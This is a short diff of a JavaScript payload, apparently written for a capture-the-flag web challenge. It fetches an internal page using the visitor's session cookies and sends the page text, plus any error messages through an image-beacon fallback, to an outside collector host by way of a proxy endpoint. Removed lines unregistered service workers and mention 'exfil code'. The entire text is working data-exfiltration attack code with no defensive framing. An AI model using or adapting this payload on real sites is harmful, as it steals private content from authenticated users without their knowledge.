@@ -1,13 +1,12 @@
-navigator.serviceWorker.getRegistrations().then(regs => regs.forEach(r => r.unregister()));
-// ... rest of your exfil code
 fetch('/internal/review', { credentials: 'include' })
-  .then(r => {
-    if (!r.ok) throw new Error('Status: ' + r.status);
-    return r.text();
-  })
-  .then(t => { /* exfil success */ })
-  .catch(err => {
+  .then(r => r.text())
+  .then(t => {
     fetch('/proxy?url=' + encodeURIComponent(
-      'https://ameez-ctf.free.beeceptor.com' + encodeURIComponent(err.message)
+      'https://ameez-ctf.free.beeceptor.com/leak?d=' + encodeURIComponent(t)
     ));
+  })
+  .catch(e => {
+    new Image().src = '/proxy?url=' + encodeURIComponent(
+      'https://ameez-ctf.free.beeceptor.com/err?d=' + encodeURIComponent(String(e))
+    );
   });
